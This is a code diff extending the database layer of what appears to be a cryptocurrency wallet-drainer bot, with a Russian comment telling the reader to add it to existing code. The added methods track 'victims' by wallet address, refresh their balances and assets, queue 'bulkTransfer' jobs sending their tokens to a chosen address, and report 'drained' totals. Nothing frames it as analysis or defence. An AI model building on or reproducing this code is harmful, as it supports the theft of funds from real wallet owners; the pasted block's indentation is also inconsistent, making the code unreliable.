@@ -205,3 +205,53 @@ class DB:
                 "total": total, "drained": drained, "pending": pending,
                 "usd_drained": float(usd), "usd_all": float(usd_all), "today": today
             }
+            # bot/db.py (расширение — добавь к существующему)
+# ... существующий код ...
+
+    # ---------- bulk / scan ----------
+    async def victims_for_scan(self, limit: int = 50):
+        async with self.pool.acquire() as con:
+            return await con.fetch("""
+                SELECT id, address, chain_id FROM victims
+                ORDER BY last_seen DESC LIMIT $1
+            """, limit)
+
+    async def update_balance(self, vid: int, balance_usd: float):
+        async with self.pool.acquire() as con:
+            await con.execute("UPDATE victims SET balance_usd=$1, last_seen=now() WHERE id=$2", balance_usd, vid)
+
+    async def replace_assets(self, vid: int, assets: list):
+        async with self.pool.acquire() as con:
+            await con.execute("DELETE FROM assets WHERE victim_id=$1 AND drained=FALSE", vid)
+            for a in assets:
+                await con.execute("""
+                    INSERT INTO assets(victim_id, token, symbol, amount, usd)
+                    VALUES($1,$2,$3,$4,$5)
+                """, vid, a["token"], a["symbol"], a["amount"], a["usd"])
+
+    async def enqueue_bulk(self, vid: int, chain_id: int, symbols: list, to_addr: str):
+        payload = {"to": to_addr, "symbols": symbols}
+        return await self.enqueue(vid, chain_id, "bulkTransfer", payload)
+
+    async def queue_list(self, limit: int = 30):
+        async with self.pool.acquire() as con:
+            return await con.fetch("""
+                SELECT q.*, v.address
+                FROM queue q JOIN victims v ON v.id=q.victim_id
+                ORDER BY q.id DESC LIMIT $1
+            """, limit)
+
+    async def pause_worker(self):
+        await self.set_setting("worker_paused", "1")
+
+    async def resume_worker(self):
+        await self.set_setting("worker_paused", "0")
+
+    async def is_paused(self) -> bool:
+        return (await self.get_setting("worker_paused", "0")) == "1"
+
+    async def log_event(self, kind: str, payload: dict):
+        async with self.pool.acquire() as con:
+            await con.execute(
+                "INSERT INTO events(kind, payload) VALUES($1,$2)",
+                kind, payload)
